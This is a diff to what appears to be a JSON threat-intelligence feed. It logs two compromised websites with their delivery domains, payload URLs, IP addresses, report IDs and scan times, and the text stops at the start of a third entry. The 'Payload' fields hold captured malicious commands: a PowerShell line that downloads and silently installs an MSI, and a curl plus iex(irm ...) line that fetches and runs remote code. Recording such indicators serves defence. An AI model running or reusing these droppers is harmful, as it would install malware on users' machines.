@@ -1,5 +1,56 @@
 [
   {
+    "UrlDomain": "rutstudio.pl",
+    "DeliveryUrl": [
+      "ter.megerebete.click",
+      "stratuopro.com"
+    ],
+    "PayloadUrl": [
+      "https://stratuopro.com/x"
+    ],
+    "IP": [
+      "194.181.228.55"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://stratuopro.com/x"
+    ],
+    "ReportId": "cmxgedjhc03c70omlduo7clid",
+    "ScannedAt": "2026-12-09T17:23:52.232000+00:00"
+  },
+  {
+    "UrlDomain": "www.j-fire.com",
+    "DeliveryUrl": [
+      "cap.gramspin.win",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "66.33.213.115"
+    ],
+    "Related": [
+      {
+        "Value": "https://cap.gramspin.win/j/54d52bcc9cc2480a8be06baa496a44e24631272a62d5e5a0?_v=29947273",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxge2fk8033c0omln3w22wvp",
+    "ScannedAt": "2026-12-09T17:15:13.930000+00:00"
+  },
+  {
     "UrlDomain": "lauramarrone.ar",
     "DeliveryUrl": [
       "sentrydb.org",
